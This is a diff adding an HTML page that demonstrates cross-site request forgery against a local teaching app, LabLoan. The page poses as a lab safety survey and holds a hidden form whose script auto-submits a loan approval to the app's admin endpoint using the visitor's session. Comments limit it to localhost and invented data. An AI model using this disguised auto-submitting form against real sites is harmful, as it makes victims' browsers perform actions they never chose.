@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<!--
+  CSRF demo (new concept 2). An invented "survey" page that a student sends to the lab admin.
+  When the admin opens it while logged in to LabLoan, the hidden form below sends
+  "approve loan 1" to LabLoan at once, using the admin's own browser and cookie.
+  The form has NO csrf_token, because this page cannot read one from LabLoan.
+  Serve it with:  python -m http.server 8000 --directory demos
+  then open:      http://localhost:8000/forged_approve.html
+  Only for our own app on localhost, with invented data.
+-->
+<html>
+<head><title>Lab safety survey</title></head>
+<body style="font-family: Arial, sans-serif; text-align: center; padding-top: 80px;">
+  <h1>Lab safety survey 2026</h1>
+  <p>Loading the questions, please wait...</p>
+
+  <form id="forged" method="POST" action="http://localhost:5000/admin/loans/1/decide">
+    <input type="hidden" name="action" value="approve">
+  </form>
+  <script>
+    document.getElementById("forged").submit();
+  </script>
+</body>
+</html>
